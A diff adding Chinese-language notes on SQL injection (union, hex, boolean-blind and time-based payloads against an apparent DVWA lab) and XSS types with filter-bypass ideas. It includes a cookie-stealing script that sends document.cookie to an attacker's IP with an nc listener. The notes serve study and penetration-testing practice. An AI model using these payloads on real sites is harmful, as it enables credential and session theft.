@@ -124,3 +124,89 @@ admin' --
 ## 7 导出表中所有需要的字段，比如user,password
 -1' union select concat(user,':',password),2 from users #
 
+## 8   16进制脱库
+-1' UNION SELECT table_name, 2 FROM information_schema.tables WHERE table_schema=0x64767761#
+```python
+'dvwa'.encode('ascii').hex()   # >> '64767761'
+```
+
+# 布尔盲注（Boolean - Blind SQLi）入门
+
+当目标网站关闭了错误回显（不显示数据库报错信息），也不直接返回查询结果时，我们只能通过页面的两种状态（例如“正常加载” vs “404/504 错误”、“内容存在” vs “内容不存在”）来判断 SQL 注入 Payload 是否执行成功。这种“瞎子摸象”式的攻击方式就称为 布尔盲注.
+
+SQL 盲注（Blind SQL Injection）​ 领域。这是一个需要极高耐心和逻辑思维的黑客技术，但也是最接近真实攻防场景的渗透测试方法。
+
+## 设一个 输入框没有做SQLi防御,但输出框只回复Y or N , 当注入的Sql语句是正确有值的就会Y, 错误无值的就会N
+我们慢慢来测出当前数据库名是什么！
+### 观察输出破解
+1 先猜长度
+-1' and length(database())=1#
+-1' and length(database())=2#
+-1' and length(database())=3#
+...
+
+ 2 再猜首字符
+-1' AND ascii(substr(database(),1,1))=100 #
+
+ 3 再猜后面字符 直至全部解出
+-1' AND ascii(substr(database(),2,1))=118 #
+-1' AND ascii(substr(database(),3,1))=118 #
+...
+
+### 时间盲注
+构造如下payload
+1' AND IF(ascii(substr(database(),1,1))=100, sleep(5), 0)#
+如何查询成功就传延迟5秒, 之后的步骤就是猜字符
+
+
+
+=====================================================================
+XSS (cross-site scripting, 跨站脚本攻击)
+
+# 分类
+反射型（Reflected）：
+
+	特点：像乒乓球一样，打过去立刻弹回来（非持久化）。
+
+	场景：搜索框、错误提示。
+
+	利用：需要诱骗用户点击特制的恶意链接（钓鱼）。
+
+存储型（Stored）：
+
+	特点：像地雷一样，埋在数据库里，谁踩谁炸（持久化）。
+
+	场景：评论区、留言板、用户昵称。
+
+	利用：最危险！管理员看了评论，管理员中招。
+
+DOM 型（DOM-based）：
+
+	特点：不经过服务器，纯粹在前端 JS 代码里出问题。
+
+	场景：前端路由 #（锚点）的处理。
+
+# 设: 有一系统的输入框完全不防御XSS Reflected, 那么可以有哪些操作
+
+## 1 窃取 Cookie
+在我的服务器开启监听:   nc -lvnp 8888
+在网页输入框中输入:  <script>new Image().src="http://你的IP地址:8888/?c="+document.cookie;</script>
+
+
+# Medium 级别 XSS 常见绕过技巧清单
+Medium 级别的防御逻辑不再是简单的“黑名单”，而是使用了正则表达式过滤。
+
+## 1. 大小写混淆
+过滤规则通常不区分大小写，但浏览器解析是区分的。通过混写让正则匹配失效
+
+## 2. 双写标签
+过滤逻辑可能是 str_replace("<script>", "", $var)。把标签写两遍，过滤掉第一个，剩下一个生效。
+
+## 3. 利用 img 标签 (事件触发)
+避开 script 关键字，使用自带 onerror 事件的标签。图片加载失败时触发 JS。
+
+## 4. 利用 body 标签 (事件触发)
+利用页面加载完毕时触发的事件。
+
+5. 伪协议 (Data URI)
+将 JS 代码作为 URL 协议嵌入，常用于 <a> 或 <iframe> 标签。
